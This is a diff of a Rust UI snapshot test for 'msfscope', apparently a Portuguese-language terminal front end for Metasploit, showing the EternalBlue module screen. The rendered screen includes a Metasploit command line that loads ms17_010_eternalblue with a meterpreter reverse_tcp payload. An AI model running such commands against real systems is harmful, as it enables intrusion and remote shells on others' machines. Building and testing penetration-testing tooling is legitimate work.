@@ -1,29 +1,28 @@
 ---
 source: src/ui/snapshots.rs
-assertion_line: 46
-expression: "render(Tab::Usar, 80, 24, |a|\n{ a.chosen = Some(\"exploit/windows/smb/ms17_010_eternalblue\".into()); })"
+expression: "render(80, 24, |a| a.use_module(EB))"
 ---
- msfscope · Metasploit Framework                                      4 módulos 
- 1 Busca  2 Favs  3 Usar  4 Result.  5 Sessões  6 Shell  7 Ajuda                
-exploit/windows/smb/ms17_010_eternalblue                                        
-exploit  average  check: sim                                                    
- Options   Advanced   Payload   Target   Info                                   
-┌ Options ─────────────────────────────────────────────────────────────────────┐
-│PREPARAR O MÓDULO                                                             │
-│Aqui vão os campos de cada option (RHOSTS, RPORT, payload, target...),        │
-│montados a partir do próprio módulo, com o obrigatório em destaque.           │
-│                                                                              │
-│NESTA VERSÃO                                                                  │
-│A interface está pronta; ligar os campos e a execução ao Metasploit é o       │
-│próximo passo. Por ora, nada é enviado ao msfconsole.                         │
-│                                                                              │
-│                                                                              │
-│                                                                              │
-│                                                                              │
-│                                                                              │
-│                                                                              │
-│                                                                              │
-│                                                                              │
-│                                                                              │
-└──────────────────────────────────────────────────────────────────────────────┘
- PgUp/PgDn rolar  Tab abas  q sair
+ ◆ default  Usar › windows/smb/ms17_010_eternalblue                   4 módulos
+╭─ msfscope ───────╮╭─ Usar ──────────────── windows/smb/ms17_010_eternalblue ─╮
+│ GERAL            ││ ALVO                                                     │
+│  1 Início        ││▌RHOSTS     obrigatório                                 ! │
+│                  ││ RPORT      445                                         ✓ │
+│ MÓDULOS          ││ SMBUser    opcional                                    · │
+│  2 Busca       4 ││ SMBPass    opcional                                    · │
+│  3 Favoritos     ││                                                          │
+│                  ││ PAYLOAD / RETORNO                                        │
+│ EXECUÇÃO         ││ PAYLOAD    windows/x64/meterpreter/reverse_tcp         ✓ │
+│▌ 4 Usar          ││ LHOST      obrigatório                                 ! │
+│  5 Scripts       ││ LPORT      4444                                        ✓ │
+│  6 Jobs          ││                                                          │
+│                  ││                                                          │
+│ WORKSPACE        ││                                                          │
+│  7 Hosts         ││  falta RHOSTS, LHOST                                     │
+│  8 Sessões       │╰─ conjunto comum; a lista exata vem com o motor ──────────╯
+│  9 Console       │╭─ Comandos ───────────────────────────────────── y copia ─╮
+│                  ││ use exploit/windows/smb/ms17_010_eternalblue; set        │
+│                  ││ PAYLOAD windows/x64/meterpreter/reverse_tcp; set RPORT   │
+│                  ││ 445; set LPORT 4444; run -j                              │
+│                  ││                                                          │
+╰──────────────────╯╰──────────────────────────────────────────────────────────╯
+ LISTA  Enter editar  Esc voltar  y copiar                Espaço ações  ? ajuda
